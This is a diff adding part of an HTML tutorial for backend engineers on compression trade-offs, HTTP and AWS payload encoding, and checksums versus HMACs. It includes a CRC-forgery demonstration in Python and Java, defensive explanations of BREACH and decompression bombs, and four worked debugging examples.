+  <li><strong>Tiny payloads:</strong> gzip adds an 18-byte header and trailer, and a 300-byte message has little internal repetition. The measured <code>{"ok":true}</code> went from 11 to 31 bytes. Use a size threshold (often around 1 KB; CloudFront does not compress objects under 1,000 bytes, and API Gateway REST APIs have a configurable minimum), or a zstd dictionary.</li>
+  <li><strong>CPU-bound services on fast networks:</strong> see the napkin estimate above. Measure CPU before and after.</li>
+  <li><strong>Secrets next to attacker-controlled input:</strong> see BREACH below.</li>
+</ul>
+
+<p>When you combine compression with encryption, <strong>compress first, then encrypt</strong>. Good ciphertext is indistinguishable from random bytes, so compressing after encryption does nothing. But compressing first means the ciphertext length reveals how compressible the plaintext was, and that small leak is the next unknown unknown.</p>
+
+<aside class="callout unknown">
+  <p class="callout-title" data-icon="?">Unknown unknown: CRIME and BREACH, compression as a side channel</p>
+  <p>If a response contains a secret (a CSRF token, a session ID) <em>and</em> some text the attacker controls (a reflected search term), compression makes the response shorter when the attacker’s text matches part of the secret, because the compressor turns the repeat into a cheap back-reference. By observing encrypted response sizes over many requests, the attacker guesses the secret one character at a time, without ever decrypting anything. CRIME (Rizzo and Duong, 2012) did this against TLS-level compression, which is why TLS compression was disabled everywhere and removed in TLS 1.3. BREACH (Gluck, Harris and Prado, Black Hat USA 2013) did it against ordinary HTTP response compression, which is still on. <b>Use it:</b> do not compress responses that mix secrets with reflected input; or keep secrets out of compressed bodies; or mask tokens with a fresh random value per response so they never repeat. Ask this question whenever someone compresses something that contains a token.</p>
+</aside>
+
+<aside class="callout unknown">
+  <p class="callout-title" data-icon="?">Unknown unknown: decompression bombs</p>
+  <p>DEFLATE can reach about 1032:1 on maximally repetitive input (the zlib documentation gives this figure), and nesting archives multiplies it. A 10 MB upload can expand to 10 GB in your Lambda’s memory or on your container’s disk. <b>Use it:</b> whenever you decompress data from outside your trust boundary (uploads, partner files, request bodies with <code>Content-Encoding</code>), stream it and stop at a maximum decompressed size; check entry counts and sizes when unpacking ZIPs, and reject entry names containing <code>..</code> (the “zip slip” path traversal).</p>
+</aside>
+
+<div class="misfit" id="ff-enc-compress-all">
+  <p class="misfit-head"><span>Looks like it fits</span>“Compress everything”</p>
+  <dl>
+    <dt>Why it tempts</dt><dd>Smaller is cheaper and faster to send, and compression is one config flag.</dd>
+    <dt class="fail">Why it fails</dt><dd>Compression costs CPU on both ends and only pays when there is redundancy and the link is the bottleneck. Small, random or already-compressed payloads grow; CPU-bound services slow down; secrets next to user input leak.</dd>
+    <dt>Breaking input</dt><dd><code>{"ok":true}</code>: 11 bytes → 31 bytes gzipped. 779,403 random bytes → 779,661 bytes (both measured above).</dd>
+    <dt class="instead">Use instead</dt><dd>Compress by rule: above a size threshold, only compressible content types, at a level chosen from a measurement, and never across a secret plus attacker input.</dd>
+    <dt>Tell-tale sign</dt><dd>A blanket setting applied to every route or every object, with no size threshold and no content-type list.</dd>
+  </dl>
+</div>
+
+<h3 id="http">HTTP: <code>Accept-Encoding</code> and <code>Content-Encoding</code></h3>
+
+<p>HTTP negotiates compression. The client lists what it can decode, <code>Accept-Encoding: gzip, deflate, br, zstd</code>; the server picks one, compresses the body, and says which in <code>Content-Encoding: br</code>. <code>Content-Length</code> is the compressed size. A cache in front must store a separate copy per encoding, which the server signals with <code>Vary: Accept-Encoding</code>; forget it and a cache can serve brotli to a client that only understands gzip. <code>Transfer-Encoding: chunked</code> is a different header about framing (how the body is split into pieces on an HTTP/1.1 connection), not compression.</p>
+
+<p>Practical defaults: browsers send <code>br</code> only over HTTPS, and Chrome and Firefox added <code>zstd</code> in 2024. Precompress static assets once at the highest brotli level at build time; compress dynamic responses at a low-to-middle level on the fly. Do not compress images or video. Request bodies can also be compressed, but many servers and API gateways do not accept a compressed request by default, so agree on it explicitly. The headers, caching and CDN side are covered in <a href="cs-web.html">Networking &amp; web for backend engineers</a>.</p>
+
+<h3 id="aws-compression">Logs, S3 objects and Kinesis payloads</h3>
+
+<ul>
+  <li><strong>CloudWatch Logs subscriptions</strong> deliver to Lambda as <code>event["awslogs"]["data"]</code>: a base64 string of gzipped JSON. Three layers, in the order the figure at the top of the page would predict. Decode base64, gunzip, then parse.</li>
+  <li><strong>S3 objects.</strong> S3 stores bytes exactly as given; it does not compress. Gzipped JSON lines are fine for archives and readable by Athena, but a single <code>.gz</code> file cannot be split across parallel readers, so one 5 GB gzip file is processed by one task. For data you will query, prefer Parquet with snappy or zstd inside, which stays splittable. Firehose can compress on delivery (GZIP, ZIP, Snappy) or convert to Parquet/ORC. If you set <code>Content-Encoding: gzip</code> on an object, S3 and CloudFront send that header with it and browsers decompress transparently on download; if you want consumers to receive the <code>.gz</code> file as is, use <code>Content-Type: application/gzip</code> instead.</li>
+  <li><strong>Kinesis payloads.</strong> Kinesis does not compress records. Compressing inside each record helps when records are large (several KB and up) and repetitive; for small records, the per-record gain is small unless you batch. That is the idea behind <strong>KPL aggregation</strong>: the Kinesis Producer Library packs many small user records into one Kinesis record (a Protobuf-based envelope with a checksum), which raises throughput per shard and, in provisioned mode, uses PUT payload units more efficiently. Consumers then must de-aggregate, which the KCL does and a plain Lambda consumer needs a small library for. Whatever you choose, put a content-type or version marker in the record (a field, or a leading byte) so a consumer can tell compressed from uncompressed during a migration.</li>
+</ul>
+
+<aside class="callout note">
+  <p class="callout-title" data-icon="·">Note</p>
+  <p>Kafka compresses per <em>batch</em> on the producer (<code>compression.type</code> = gzip, snappy, lz4 or zstd), and brokers normally store and serve the compressed batch untouched. Larger batches (a little <code>linger.ms</code>) compress better, for the same reason a single small message compresses badly: more context to find repeats in.</p>
+</aside>
+
+<h2 id="integrity">Checksums and integrity</h2>
+
+<p>Bytes change in transit and at rest more often than you would guess: a flaky NIC, a bad RAM stick, a truncated upload, a bug in a proxy, a disk sector going bad. An integrity check is a short value computed from the bytes. The receiver recomputes it and compares. The question that picks the tool is <em>who might have changed the bytes</em>: physics, or a person.</p>
+
+<div class="table-wrap">
+<table>
+  <thead><tr><th>Tool</th><th>Size</th><th>Catches</th><th>Does not catch</th><th>Where you meet it</th></tr></thead>
+  <tbody>
+    <tr><td>CRC32 / CRC32C</td><td class="num">4 B</td><td>Accidental corruption: all single-bit errors, all bursts up to 32 bits, random damage except about 1 in 4 billion</td><td>Deliberate changes: anyone can recompute or steer it</td><td>gzip and ZIP trailers, Ethernet frames, Kafka record batches (CRC32C), S3 checksums</td></tr>
+    <tr><td>Adler-32</td><td class="num">4 B</td><td>Accidents, faster than CRC, weaker on short inputs</td><td>Deliberate changes</td><td>zlib streams</td></tr>
+    <tr><td>MD5, SHA-1</td><td class="num">16 / 20 B</td><td>Accidents</td><td>Collisions crafted by an attacker (practical for both)</td><td>S3 ETags, legacy checksums, Git (SHA-1; SHA-256 support exists but is not yet the default)</td></tr>
+    <tr><td>SHA-256</td><td class="num">32 B</td><td>Any change, if you got the expected hash from a trusted place</td><td>An attacker who can replace both the data and the hash</td><td>Download pages, container image digests, S3 checksums</td></tr>
+    <tr><td>HMAC-SHA256</td><td class="num">32 B</td><td>Any change by anyone without the secret key</td><td>Leaked keys; proving to a third party who sent it</td><td>Webhook signatures, AWS request signing (SigV4)</td></tr>
+    <tr><td>Digital signature</td><td class="num">64+ B</td><td>Any change; anyone with the public key can verify</td><td>Leaked private key</td><td>JWTs (RS256/ES256), code signing, TLS certificates</td></tr>
+  </tbody>
+</table>
+</div>
+
+<p>CRCs are built from polynomial arithmetic over bits. That design is what makes them excellent at catching the error patterns hardware produces, and also what makes them useless against a person: the CRC of a modified message is a predictable function of the old CRC and the change. The code below shows both halves. Every one of 400 single-bit flips is caught. Then an attacker changes <code>"amount":100</code> to <code>"amount":900</code> and computes the matching CRC from the old CRC and the difference alone.</p>
+
+<div class="code-tabs">
+<pre><code class="language-python">import hashlib
+import hmac
+import zlib
+
+
+def flip_bit(data: bytes, bit: int) -&gt; bytes:
+    out = bytearray(data)
+    out[bit // 8] ^= 1 &lt;&lt; (bit % 8)
+    return bytes(out)
+
+
+def xor(a: bytes, b: bytes) -&gt; bytes:
+    return bytes(x ^ y for x, y in zip(a, b))
+
+
+if __name__ == "__main__":
+    msg = b'{"account":"A-1001","amount":100,"currency":"INR"}'
+    crc, sha = zlib.crc32(msg), hashlib.sha256(msg).digest()
+
+    # Accidents: every single-bit flip changes both the CRC and the hash.
+    for bit in range(len(msg) * 8):
+        damaged = flip_bit(msg, bit)
+        assert zlib.crc32(damaged) != crc
+        assert hashlib.sha256(damaged).digest() != sha
+    print(f"all {len(msg) * 8} single-bit flips detected by CRC32 and SHA-256")
+
+    # Attackers: CRC is linear over XOR. For equal-length messages,
+    # crc(a ^ d) == crc(a) ^ crc(d) ^ crc(zeros). So an attacker who changes
+    # bytes can compute the new CRC from the old one without any secret.
+    tampered = msg.replace(b'"amount":100', b'"amount":900')
+    delta = xor(msg, tampered)
+    forged_crc = crc ^ zlib.crc32(delta) ^ zlib.crc32(bytes(len(msg)))
+    assert forged_crc == zlib.crc32(tampered)
+    print(f"CRC of tampered message predicted without reading it: {forged_crc:08x}")
+
+    # SHA-256 has no such shortcut, but anyone can recompute it over the new bytes.
+    # Tamper *detection* needs a secret: an HMAC (or a signature).
+    key = b"server-side secret"
+    tag = hmac.new(key, msg, hashlib.sha256).digest()
+    assert not hmac.compare_digest(tag, hmac.new(key, tampered, hashlib.sha256).digest())
+    print("all checks passed")</code></pre>
+<pre><code class="language-java">import java.nio.charset.StandardCharsets;
+import java.security.MessageDigest;
+import java.util.Arrays;
+import java.util.zip.CRC32;
+import javax.crypto.Mac;
+import javax.crypto.spec.SecretKeySpec;
+
+public class IntegrityCheck {
+    static void check(boolean ok, String msg) { if (!ok) throw new AssertionError(msg); }
+
+    static long crc32(byte[] data) {
+        CRC32 c = new CRC32();
+        c.update(data);
+        return c.getValue();
+    }
+
+    static byte[] sha256(byte[] data) throws Exception {
+        return MessageDigest.getInstance("SHA-256").digest(data);
+    }
+
+    static byte[] hmac(byte[] key, byte[] data) throws Exception {
+        Mac mac = Mac.getInstance("HmacSHA256");
+        mac.init(new SecretKeySpec(key, "HmacSHA256"));
+        return mac.doFinal(data);
+    }
+
+    public static void main(String[] args) throws Exception {
+        byte[] msg = "{\"account\":\"A-1001\",\"amount\":100,\"currency\":\"INR\"}".getBytes(StandardCharsets.UTF_8);
+        long crc = crc32(msg);
+        byte[] sha = sha256(msg);
+
+        for (int bit = 0; bit &lt; msg.length * 8; bit++) {
+            byte[] damaged = msg.clone();
+            damaged[bit / 8] ^= (byte) (1 &lt;&lt; (bit % 8));
+            check(crc32(damaged) != crc, "CRC missed bit " + bit);
+            check(!Arrays.equals(sha256(damaged), sha), "SHA missed bit " + bit);
+        }
+        System.out.println("all " + msg.length * 8 + " single-bit flips detected");
+
+        // Linearity: crc(a ^ d) == crc(a) ^ crc(d) ^ crc(zeros) for equal lengths.
+        byte[] tampered = new String(msg, StandardCharsets.UTF_8)
+            .replace("\"amount\":100", "\"amount\":900").getBytes(StandardCharsets.UTF_8);
+        byte[] delta = new byte[msg.length];
+        for (int i = 0; i &lt; msg.length; i++) delta[i] = (byte) (msg[i] ^ tampered[i]);
+        long forged = crc ^ crc32(delta) ^ crc32(new byte[msg.length]);
+        check(forged == crc32(tampered), "CRC is predictable under tampering");
+        System.out.printf("forged CRC: %08x%n", forged);
+
+        byte[] key = "server-side secret".getBytes(StandardCharsets.UTF_8);
+        check(!MessageDigest.isEqual(hmac(key, msg), hmac(key, tampered)), "HMAC detects tampering");
+        System.out.println("all checks passed");
+    }
+}</code></pre>
+</div>
+<p class="code-note">The identity <code>crc(a ⊕ d) = crc(a) ⊕ crc(d) ⊕ crc(0ⁿ)</code> holds for equal-length inputs because a CRC is linear over XOR apart from fixed initial and final constants, which the <code>crc(0ⁿ)</code> term cancels. Compare HMACs with <code>hmac.compare_digest</code> / <code>MessageDigest.isEqual</code>, which take the same time whether the first byte or the last differs; <code>==</code> on byte arrays can leak how many leading bytes matched.</p>
+
+<div class="misfit" id="ff-enc-crc-tamper">
+  <p class="misfit-head"><span>Looks like it fits</span>A CRC (or plain hash) as tamper protection</p>
+  <dl>
+    <dt>Why it tempts</dt><dd>It catches every corruption you have ever seen in testing, and the message already has a checksum field.</dd>
+    <dt class="fail">Why it fails</dt><dd>Nothing in a CRC or an unkeyed hash is secret. Whoever changes the message recomputes the checksum. With a CRC they do not even need the full message: the change alone predicts the new value.</dd>
+    <dt>Breaking input</dt><dd><code>"amount":100</code> → <code>"amount":900</code>; forged CRC <code>b4120298</code> matches the tampered message (computed above without reading it).</dd>
+    <dt class="instead">Use instead</dt><dd>HMAC with a server-side key for messages between your own services; a digital signature when third parties must verify. See <a href="cs-auth-crypto.html">the crypto page</a>.</dd>
+    <dt>Tell-tale sign</dt><dd>The data crosses a boundary someone else controls (a client, a partner, a public bucket), and the only check is a checksum that travels with it.</dd>
+  </dl>
+</div>
+
+<h3 id="etags">ETags, Content-MD5 and S3 checksums</h3>
+
+<p>S3 returns an <strong>ETag</strong> for every object. For an object uploaded in a single PUT with no encryption or SSE-S3, it is the hex MD5 of the bytes, and many tools use it as a free checksum. For a multipart upload it is not: it is the MD5 of the concatenated binary MD5s of the parts, followed by <code>-</code> and the part count (<code>"…-12"</code>). For objects encrypted with SSE-KMS or SSE-C it is not an MD5 of the content at all. So “compare the ETag with my local MD5” fails for every large file uploaded by the CLI, which uses multipart above a threshold.</p>
+
+<p>Better options: send <code>Content-MD5</code> (or one of S3’s additional checksum headers) on upload, so S3 rejects the PUT if the bytes it received do not match; and use S3’s checksum support (CRC32, CRC32C, CRC64NVME, SHA-1, SHA-256), which stores a checksum you can retrieve later. Recent AWS SDK versions compute a CRC-based checksum on uploads by default.</p>
+
+<details class="think">
+  <summary><span class="q">A nightly job compares each S3 object’s ETag with the MD5 of the source file and flags mismatches. It flags only the files over 8 MB. What is happening?</span></summary>
+  <div class="a"><p>The CLI and SDK transfer managers switch to multipart upload above a threshold (8 MB is the AWS CLI default). Multipart ETags are an MD5 of part MD5s with a <code>-N</code> suffix, never the MD5 of the whole file. The data is fine; the check is wrong. Compare against a checksum S3 computes over the whole object (or compute the multipart-style ETag yourself with the same part size), and record the part size you used.</p></div>
+</details>
+
+<aside class="callout unknown">
+  <p class="callout-title" data-icon="?">Unknown unknown: the end-to-end argument</p>
+  <p>TCP has a checksum, TLS has authentication, S3 has checksums. Yet corrupt data still reaches applications, because corruption can happen <em>between</em> the checked layers: in memory before the write, in a buggy proxy that re-encodes, in your own serializer. Saltzer, Reed and Clark (1984, “End-to-end arguments in system design”) argued that a function like integrity can only be completely provided by the endpoints; lower layers can make it cheaper but not complete. Stone and Partridge (2000) found that corrupted packets passing TCP’s 16-bit checksum were far more common than the checksum’s theory suggested. <b>Use it:</b> for data that matters (financial records, backups, ML training sets), compute a checksum where the data is created and verify it where it is consumed, regardless of what the transport promises.</p>
+</aside>
+
+<h2 id="worked">Worked examples</h2>
+
+<h3 id="worked-size">Worked example 1: the item that tripled</h3>
+
+<p>Back to the hook. Writes to the commentary item fail with the DynamoDB item-size error since Hindi commentary went live. Staging items peaked at 190 KB.</p>
+
+<ol class="trace">
+  <li><span class="tag">S</span> The limit is 400 KB per item, measured in UTF-8 bytes of attribute names and values. Same lines per match, so the bytes <em>per line</em> grew. Question: by how much, and in which layer?</li>
+  <li><span class="tag">O</span> List every layer between commentary text and stored bytes. Producer: Python <code>json.dumps(event)</code> with defaults. Envelope: the event JSON is placed as a string field inside a wrapper, then base64-encoded “so it survives any transport”. Consumer: stores the payload string in a list attribute. Four candidate multipliers: script, JSON escaping, string-in-string escaping, base64.</li>
+  <li><span class="tag">L</span> Measure one line in both languages at each layer (the <a href="#base64">code above</a>). English: 81 B as UTF-8 JSON, 124 B as stored (1.53×). Hindi: 179 B as UTF-8 JSON, 500 B as stored (2.79×). Two effects stack: Hindi is about 2.2× the UTF-8 bytes of an English sentence of similar length, and the encoding layers multiply it by 2.79 instead of 1.53.</li>
+  <li class="wrong"><span class="tag">V</span> “Hindi lines are longer. Keep 120 lines instead of 200.” It stops the errors today. It also treats the symptom: the 2.79× is still there, the next language or a burst of emoji crosses the line again, and users lose history for no reason.</li>
+  <li class="aha"><span class="tag">O</span> None of the three encoding layers carries information. <code>स</code> says what the UTF-8 bytes <code>E0 A4 B8</code> already said, the extra backslashes exist only because JSON was put inside JSON, and base64 protects bytes that were already valid text. The fix is to remove layers, not to shrink content.</li>
+  <li><span class="tag">V</span> Producer: <code>ensure_ascii=False</code>, UTF-8 bytes. Envelope: the event as a nested JSON object, not a string; no base64 (DynamoDB stores UTF-8 strings natively and has a Binary type when you really have bytes). Consumer: gzip the list of lines into one Binary attribute. Estimate: if 190 KB English items were 1.53× their content, content was about 124 KB; Hindi content is about 2.2× that, roughly 275 KB, which fits, and gzip adds headroom.</li>
+  <li><span class="tag">E</span> Try to break it. Largest-bytes case: a Hindi line full of emoji (4 bytes each). Guard: compute the serialized item size before <code>PutItem</code>, alert at 70% of 400 KB, and above a hard threshold move the payload to S3 and store a pointer (a standard DynamoDB pattern for large items). Migration: old consumers expect base64, so add a <code>payloadVersion</code> field and deploy consumers that accept both first.</li>
+  <li><span class="tag">D</span> “Writes fail because the item limit is in bytes and our encoding stack inflates Hindi 2.8× versus 1.5× for English. We are removing two redundant layers and compressing the stored list, which brings items back to roughly 275 KB before compression. A size guard alerts at 70% of the limit. Consumers ship first with a version flag.”</li>
+  <li><span class="tag">Debrief</span> Sized the item in characters of English; the limit is in bytes of the wire format. Missed at L: test with the most byte-heavy script, not the most common one.</li>
+</ol>
+
+<h3 id="worked-csv">Worked example 2: names garbled after a CSV import</h3>
+
+<p>An operations team uploads player lists exported from Excel to S3; a Lambda imports them into DynamoDB. Last month the importer crashed with <code>UnicodeDecodeError</code> on one team’s file. A developer changed <code>body.decode("utf-8")</code> to <code>body.decode("latin-1")</code> “because Latin-1 never fails”. Now some imports show <code>JosÃ©</code> instead of <code>José</code>, and rows from those same files have no player ID.</p>
+
+<ol class="trace">
+  <li><span class="tag">S</span> Two symptoms, only in some files. Before the change: one team’s files crashed. After: the <em>other</em> team’s files are garbled. Question: what differs between the files?</li>
+  <li><span class="tag">O</span> Hops: Excel “Save as” (the file type chosen sets the encoding) → S3 (stores bytes as given) → Lambda decode → <code>csv.DictReader</code> → DynamoDB (UTF-8) → UI. Only two hops turn bytes into text: Excel’s save and the Lambda’s decode.</li>
+  <li><span class="tag">L</span> Look at bytes, not text: <code>aws s3 cp s3://bucket/file.csv - | head -c 48 | xxd</code>. File from team A starts <code>EF BB BF</code> and has <code>C3 A9</code> for <code>é</code>: UTF-8 with a BOM (“CSV UTF-8”). File from team B has no BOM and <code>E9</code> for <code>é</code>: Windows-1252 (plain “CSV”).</li>
+  <li class="wrong"><span class="tag">V</span> “Go back to UTF-8 with <code>errors="replace"</code> so nothing crashes.” Team B’s names become <code>Jos&#xFFFD;</code>, and that loss is permanent.</li>
+  <li class="aha"><span class="tag">O</span> The encoding is a property of each file, not a setting of the importer. Latin-1 “never fails” because it maps every byte to some character, so it also never notices that it is wrong. It turned team A’s <code>C3 A9</code> into <code>Ã©</code> and team A’s BOM into <code>ï»¿</code>, glued to the first header, so the <code>playerId</code> column lookup found nothing.</li>
+  <li><span class="tag">V</span> Decode with <code>"utf-8-sig"</code> (UTF-8, BOM stripped if present). If that raises, decode as Windows-1252 explicitly and log which file needed it, or reject the file with “save as CSV UTF-8” if the business prefers a strict contract. Repair existing rows: Latin-1 decoding is a 1:1 byte mapping, so <code>s.encode("latin-1").decode("utf-8")</code> restores team A’s names exactly. Apply it only to rows from files that were UTF-8, which the import log can identify.</li>
+  <li><span class="tag">E</span> Fixtures: UTF-8 with BOM, UTF-8 without BOM, Windows-1252, a name with <code>Đ</code> (UTF-8 <code>C4 90</code>, the byte <code>0x90</code> is unassigned in Windows-1252) and an emoji. Assert names and the first column survive each. Add CSV-injection defusing while you are in the file.</li>
+  <li><span class="tag">D</span> “Two teams export different encodings. The importer now detects UTF-8 (with or without BOM) and falls back to Windows-1252 explicitly. 312 garbled rows are repairable exactly and will be fixed by a script tonight; nothing was lost.” (Count your own rows; the number here is the shape of the message.)</li>
+  <li><span class="tag">Debrief</span> Fixed an error by choosing a decoder that cannot report errors. Missed at L: look at the bytes of both files before choosing.</li>
+</ol>
+
+<h3 id="worked-schema">Worked example 3: a schema change that broke consumers silently</h3>
+
+<p>The scoring service publishes <code>PointScored</code> Protobuf messages to Kinesis. Three consumers: a stats Lambda, the commentary Lambda, an archiver to S3. Overnight, the stats dashboard shows producer retries spiking during tiebreaks. No deserialization errors anywhere. The producer was deployed yesterday; consumers were not.</p>
+
+<ol class="trace">
+  <li><span class="tag">S</span> A metric derived from a field changed meaning or value after a producer-only deploy, with no errors. Question: is the producer really retrying, or is the field being misread?</li>
+  <li class="wrong"><span class="tag">V</span> “Network trouble, the producer is retrying.” Producer logs and Kinesis <code>PutRecords</code> metrics show no failures and no retries. Hypothesis dead in ten minutes, which is the point of testing it first.</li>
+  <li><span class="tag">O</span> If the producer is not retrying, the consumer is <em>reading</em> retries that are not there. What changed in the bytes? Diff the <code>.proto</code> across the deploy: a cleanup PR last month deleted <code>int32 retry_count = 7</code> as unused; yesterday’s PR added <code>int32 tiebreak_points = 7</code>.</li>
+  <li><span class="tag">L</span> Decode one record without a schema (<code>protoc --decode_raw</code>): field 7 appears only during tiebreaks, with values 0–7. Exactly the “retry” values on the dashboard.</li>
+  <li class="aha"><span class="tag">O</span> The field number is the contract; the name is documentation. Old consumers still have <code>retry_count = 7</code> compiled in, and both are varints, so the bytes parse perfectly with the wrong meaning. Protobuf cannot detect this. Only a rule can.</li>
+  <li><span class="tag">V</span> Producer hotfix: move <code>tiebreak_points</code> to a new number (say 9) and add <code>reserved 7; reserved "retry_count";</code>. Archived messages from the bad window carry field 7 with the new meaning; tag them by producer version (the envelope has one) and backfill.</li>
+  <li><span class="tag">E</span> Prevent the class, not the instance: run <code>buf breaking</code> (or an equivalent check) in CI against the main branch, which flags a deleted field without a reservation; or put the schema in a registry with a compatibility mode, which rejects the publish.</li>
+  <li><span class="tag">D</span> “No producer retries occurred. A field number was reused, so un-upgraded consumers read tiebreak points as retries. Fixed by renumbering and reserving 7; S3 data from 21:00–07:00 will be corrected by producer version. CI now blocks field-number reuse.”</li>
+  <li><span class="tag">Debrief</span> Deleting a field number freed nothing; it should have been reserved. Missed at E (of the cleanup PR): ask what an old reader does with these bytes.</li>
+</ol>
+
+<h3 id="worked-p99">Worked example 4: compression made p99 worse</h3>
+
+<p>The second half of the hook. “Gzip everything” did two things: it gzipped the commentary list inside each DynamoDB item, and it turned on response compression at the maximum level for every route of the read API, a Quarkus service on small two-vCPU containers. Most callers are other services in the same region. p50 barely moved; p99 roughly doubled.</p>
+
+<ol class="trace">
+  <li><span class="tag">S</span> Tail latency up, median flat, after a change that should only reduce bytes. Question: which requests got slower, and what resource are they waiting for?</li>
+  <li><span class="tag">O</span> Latency = time queued for a worker + CPU time (read, decompress, serialize, compress) + network time. Compression moved work from the network term to the CPU term, in proportion to response size.</li>
+  <li><span class="tag">L</span> Split latency by response size. Under 1 KB: unchanged. The 2–5 MB full-match timelines: much slower. Container CPU near 100% during match-point bursts, when many large timelines are requested at once.</li>
+  <li class="wrong"><span class="tag">V</span> “The load balancer or network got slower.” ALB’s <code>TargetResponseTime</code> includes the time the target takes, and it rose with CPU. The time is inside the service.</li>
+  <li class="aha"><span class="tag">O</span> Napkin: level 9 costs on the order of 80 ms of CPU per 4 MB and saves about 27 ms on a 1 Gbit/s internal link. Worse, the CPU spent on one big response delays every request queued behind it on that container, which is why the tail moved and the median did not. And the service was doing pointless work: decompress the stored gzip, parse, re-serialize, recompress.</li>
+  <li><span class="tag">V</span> Level 1 for dynamic responses (or zstd for clients that accept it); a 1 KB minimum; no compression for already-compressed content types. For the large timelines, which change only when a point is scored: serve the stored gzip bytes directly with <code>Content-Encoding: gzip</code> when the client’s <code>Accept-Encoding</code> allows it, so the hot path does no compression at all.</li>
+  <li><span class="tag">E</span> Load test with the production response-size distribution, not uniform small requests. Check that every internal client actually sends <code>Accept-Encoding</code>; a client that does not gets the decompressed path, which must still be correct. Keep compression on for the public mobile app, where the link is the bottleneck.</li>
+  <li><span class="tag">D</span> “Compression traded a fast network for a scarce CPU. We now pass stored gzip through untouched, compress dynamic responses at level 1 above 1 KB, and the p99 is back under the old baseline in the load test.”</li>
+  <li><span class="tag">Debrief</span> Applied a bandwidth fix to a path whose bottleneck was CPU. Missed at O: name the bottleneck before choosing the fix.</li>
+</ol>
+
+<details class="think">
+  <summary><span class="q">You need to send a compressed and encrypted payload. Which order, and is there any situation where even the right order is a problem?</span></summary>
+  <div class="a"><p>Compress, then encrypt. Ciphertext looks random, so compressing after encryption saves nothing. The problem case is when the plaintext mixes a secret with data an attacker can influence: the compressed (and therefore encrypted) length then leaks whether the attacker’s guess matched the secret. That is CRIME and BREACH. In that case, compress the parts separately, keep the secret out of the compressed stream, or do not compress.</p></div>
+</details>
+
+<h2 id="false-friends">Looks like it fits, but doesn’t</h2>
+
+<p>Encoding bugs rarely come from not knowing a format. They come from a belief that is true on the test data (English text, small IDs, healthy networks, honest clients) and false on the production data. Each row links to its full entry above. Cover the right three columns and try to produce the breaking input yourself.</p>
+
+<div class="table-wrap">
+<table>
+  <thead><tr><th>Looks like</th><th>Why it fails</th><th>Breaking input</th><th>Use instead</th></tr></thead>
+  <tbody>
+    <tr><td><a href="#ff-enc-base64-crypto">Base64 as compression or protection</a></td><td>No key; 33% larger</td><td><code>cGFzc3dvcmQxMjM=</code> → <code>password123</code></td><td>Encryption for secrecy; compression for size</td></tr>
+    <tr><td><a href="#ff-enc-utf8-length">String length checks a byte limit</a></td><td>UTF-8 uses 1–4 bytes per character</td><td><code>"नमस्ते"</code>: length 6, 18 bytes</td><td>Encode, then measure</td></tr>
+    <tr><td><a href="#ff-enc-json-ids">64-bit IDs and money as JSON numbers</a></td><td>Doubles are exact only to 2<sup>53</sup> − 1</td><td><code>9007199254740993</code> → <code>…992</code></td><td>IDs as strings; money as minor units or decimal strings</td></tr>
+    <tr><td><a href="#ff-enc-proto-field">“Adding a Protobuf field is always safe”</a></td><td>Reused numbers are read with the old meaning</td><td><code>38 05</code> read as <code>retry_count = 5</code></td><td>New numbers; <code>reserved</code>; CI breaking check</td></tr>
+    <tr><td><a href="#ff-enc-zip-twice">Compressing twice</a></td><td>Compressed output has no redundancy left</td><td>109,637 B → 109,690 B</td><td>One stronger pass</td></tr>
+    <tr><td><a href="#ff-enc-compress-all">“Compress everything”</a></td><td>CPU cost; tiny and random data grow; side channels</td><td><code>{"ok":true}</code>: 11 B → 31 B</td><td>Threshold, content-type list, measured level</td></tr>
+    <tr><td><a href="#ff-enc-crc-tamper">CRC as tamper protection</a></td><td>Linear and keyless; anyone recomputes it</td><td>Forged CRC <code>b4120298</code> matches</td><td>HMAC or a signature</td></tr>
+  </tbody>
+</table>
+</div>
+
+<h2 id="transfer">Transfer: saying it in a design review</h2>
+
+<p>Format and compression choices are made in design reviews in a sentence or two, and they are hard to change afterwards because every consumer depends on them. The difference between a sentence that gets nodded through and one that gets the right decision is usually a number and a direction.</p>
+
+<div class="script">
+  <div class="line before"><div class="who">Before</div><p>“I think we should probably move to Protobuf because it’s faster and smaller, and also maybe add compression, since the payloads are getting quite big.”</p></div>
+  <div class="line after"><div class="who">After</div><p>“Our events average 3 KB of JSON, two-thirds of it repeated field names. Protobuf with a registry cuts that to about 1 KB and gives us a compatibility check on every schema change, which is the part I care about. Compression per record would gain little at 1 KB; batching would. Cost: consumers need generated classes, and we lose readable records in the console.”</p></div>
+</div>
+
+<aside class="callout call">
+  <p class="callout-title" data-icon="☎">On a call</p>
+  <p>When someone reports “the payload is too big” or “the text is garbled”, ask for one thing before any theory: “Can you paste the first 64 bytes as hex?” It moves the discussion from guesses about libraries to evidence about layers, and nine times out of ten the fingerprint (<code>EF BB BF</code>, <code>C3 A9</code> versus <code>E9</code>, <code>1F 8B</code> for gzip, <code>eyJ</code> at the start of base64 JSON) names the problem.</p>
+</aside>
+
+<h2 id="practice">Practice</h2>
+
+<p>The first group is DSA practice that exercises the same mechanics: byte patterns, escaping, framing and run-length encoding. The second group is work you can do on your own systems this week.</p>
+
+<ul class="checklist" data-key="cs-encoding-practice">
+  <li data-id="lc393"><a href="https://leetcode.com/problems/utf-8-validation/">393. UTF-8 Validation</a> <span class="diff m">Medium</span> <span class="ci-meta">The byte-pattern table from this page, as code.</span></li>
+  <li data-id="lc443"><a href="https://leetcode.com/problems/string-compression/">443. String Compression</a> <span class="diff m">Medium</span> <span class="ci-meta">Run-length encoding in place, the trick inside Parquet.</span></li>
+  <li data-id="lc271"><a href="https://leetcode.com/problems/encode-and-decode-strings/">271. Encode and Decode Strings</a> <span class="diff m">Medium</span> <span class="ci-meta">Length-prefix framing versus escaping. Premium; the problem is: serialize a list of arbitrary strings into one string and back.</span></li>
+  <li data-id="lc297"><a href="https://leetcode.com/problems/serialize-and-deserialize-binary-tree/">297. Serialize and Deserialize Binary Tree</a> <span class="diff h">Hard</span> <span class="ci-meta">Design a format; then ask how it would evolve.</span></li>
+  <li data-id="lc535"><a href="https://leetcode.com/problems/encode-and-decode-tinyurl/">535. Encode and Decode TinyURL</a> <span class="diff m">Medium</span> <span class="ci-meta">Base-62 IDs: a binary-to-text encoding of a counter.</span></li>
+  <li data-id="wire-size">Take your largest event type. Measure its size at every layer from object to stored bytes, as in worked example 1. <span class="ci-meta">Which layer adds the most?</span></li>
+  <li data-id="hexdump">Hex-dump the first 64 bytes of three real files your system ingests (<code>xxd</code>). Name the encoding of each from the bytes alone.</li>
